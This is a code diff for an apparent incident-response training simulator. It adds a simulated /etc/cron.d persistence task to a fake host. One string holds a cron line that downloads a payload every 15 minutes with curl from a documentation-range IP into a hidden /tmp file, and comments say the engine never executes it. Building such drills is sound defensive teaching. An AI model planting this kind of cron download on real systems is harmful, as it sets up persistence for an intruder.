@@ -252,6 +252,17 @@ function stamp(seconds: number): string {
   return new Date(NOW + seconds * 1000).toISOString().replace('T', ' ').slice(0, 19);
 }
 
+// The persistence the exercise's tool scheduled: a cron task that re-drops
+// the payload if containment removes it. It lives in /etc/cron.d, which
+// rkhunter's checks never read — finding it is the timeline's job, not the
+// scanner's (the eradication chapter's lesson). The engine never executes
+// /etc/cron.d entries (its crontabs live in state.crontabs), so the task is
+// inert, like everything else in the drill.
+const CRON_PERSISTENCE = `# RedTeam exercise 2027-01-15 — persistence, scheduled by the drill's tool.
+# Re-drops the payload if containment removes it. rkhunter does not read
+# /etc/cron.d — the timeline has to.
+*/15 * * * * www-data curl -s http://192.0.2.36:9000/drop -o /tmp/.portal-updates`;
+
 /**
  * The machine's state: its services, its sockets, its application. The
  * chapters that declare the host get it through `state`; the Blue Team
@@ -357,6 +368,14 @@ export function redfortAftermath(j: Game): void {
     group: 'www-data',
     mode: 'rw-r--r--',
   });
+  // The persistence: the cron task that would re-drop the payload. Containment
+  // removes the symptom; eradication has to remove this. Written directly
+  // into the node (the drill's tool did not ask the analyst's shell for
+  // permission): /etc/cron.d is root's, and the aftermath runs as whoever
+  // holds the console.
+  const cronDir = j.find('/etc/cron.d');
+  if (cronDir?.type === 'directory')
+    cronDir.children['portal-updates'] = { type: 'file', content: CRON_PERSISTENCE, owner: 'root', group: 'root', mode: 'rw-r--r--' };
   const log = j.find('/var/log/redfort-app/access.log');
   if (log?.type === 'file' && typeof log.content === 'string')
     log.content = log.content ? `${log.content}\n${EXERCISE_LOG}` : EXERCISE_LOG;
@@ -383,6 +402,9 @@ export const redfortWorld = (t: Translate): Directory =>
               ),
               samba: d({ 'smb.conf': file(SMB_CONF) }, undefined, root),
               apache2: etcApache2(),
+              // Debian's drop-in cron directory: empty until the exercise's
+              // aftermath drops its persistence task into it.
+              'cron.d': d({}, undefined, root),
             },
             undefined,
             root,
